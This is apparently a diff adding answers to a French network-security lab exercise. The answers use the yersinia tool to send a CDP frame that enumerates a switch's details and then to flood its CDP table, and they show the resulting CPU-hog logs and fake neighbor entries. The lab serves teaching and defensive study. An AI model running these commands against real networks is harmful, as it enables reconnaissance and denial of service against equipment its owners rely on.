@@ -21,6 +21,11 @@ PING linux.org (104.26.15.72) 56(84) bytes of data.
 
 > 3. En utilisant yersinia (via le mode CDP) envoyez une trame CDP et attendez quelques instants.
 
+```
+root@RED-01:~# yersinia cdp -attack 0 -interface eth0
+<*> Starting NONDOS attack sending CDP packet...
+```
+
 La capture nous affiche l'envoi de la trame CDP dans un premier temps, et quelques secondes plus tard arrive la réponse provenant de SW-01. Voici leurs contenu : 
 
 Trame malveillante envoyée par RED-01            |  Trame légitime envoyée par SW-01
@@ -29,9 +34,64 @@ Trame malveillante envoyée par RED-01            |  Trame légitime envoyée pa
 
 > 4. Que pouvez-vous déduire des informations ?
 
+Nous observons que la trame envoyée par `yersinia` est extrêmement rudimentaire et a pour unique but de déclencher une réponse de SW-01 qui peut nous donner de nombreuses informations intéressantes. Nous avons maintenant la certitude que CDP est activé sur le switch, mais nous détenons également ses noms d'hôte et de domaine, sa version IOS, son unique adresse IP (gestion), l'interface reliée à RED-01 ainsi que le VLAN natif. C'est une méthode d'énumération très simple mais assez efficace.
+
 > 5. Réalisez une attaque de type CDP flooding.
 
+```
+root@RED-01:~# yersinia cdp -attack 1 -interface eth0
+<*> Starting DOS attack flooding CDP table...
+<*> Press any key to stop the attack <*>
+```
+
+Dès le lancement de l'attaque, nous pouvons observer des logs indiquant une surcharge du CPU au niveau du commutateur : 
+
+```
+-Traceback= 2419158z 9605E5z 989BFEz 989920z 98972Dz 9858B5z 9864EBz 98647Fz 9766BFz - Process "IOSv e1000", CPU hog, PC 0x00981D25
+
+-Traceback= 2419158z 9605E5z 989BFEz 989920z 98972Dz 9858B5z 9864EBz 98647Fz 9766BFz - Process "IOSv e1000", CPU hog, PC 0x00981D25
+
+-Traceback= 2419158z 9605E5z 989BFEz 989920z 98972Dz 9858B5z 9864EBz 98647Fz 9766BFz - Process "IOSv e1000", CPU hog, PC 0x00981D25
+```
+
 > 6. Que pouvez-vous déduire des commandes show processes cpu history et sh cdp neighbors?
+
+```
+SW-01#sh processes cpu history
+      99999
+      999997777777777777777777777777777777777777777788888777777777
+  100 *****
+   90 *****
+   80 *****
+   70 *****
+   60 *****
+   50 *****
+   40 *****
+   30 *****
+   20 *****
+   10 **********************************************************
+     0....5....1....1....2....2....3....3....4....4....5....5....6
+               0    5    0    5    0    5    0    5    0    5    0
+               CPU% per second (last 60 seconds)
+```
+
+Étant donné que l'attaque n'a duré que quelques secondes, il est plus intéressant d'observer l'impact à l'échelle des dernières secondes. Pour des attaques prolongées, il serait judicieux d'observer les résultats à l'échelle des minutes, voire des heures.
+
+```
+SW-01#sh cdp neighbors
+Capability Codes: R - Router, T - Trans Bridge, B - Source Route Bridge
+                  S - Switch, H - Host, I - IGMP, r - Repeater, P - Phone,
+                  D - Remote, C - CVTA, M - Two-port Mac Relay
+
+Device ID        Local Intrfce     Holdtme    Capability  Platform  Port ID
+...
+VV00000          Gig 0/2           229            R T B r yersinia  Eth 0
+000NNNN          Gig 0/2           228            R B H r yersinia  Eth 0
+RR00000          Gig 0/2           228          R T S H I yersinia  Eth 0
+000RRRR          Gig 0/2           227             R B r  yersinia  Eth 0
+RRRR000          Gig 0/2           226            R T B S yersinia  Eth 0
+...
+```
 
 > 7. Quelles sont les limitations de cette technique ?
 
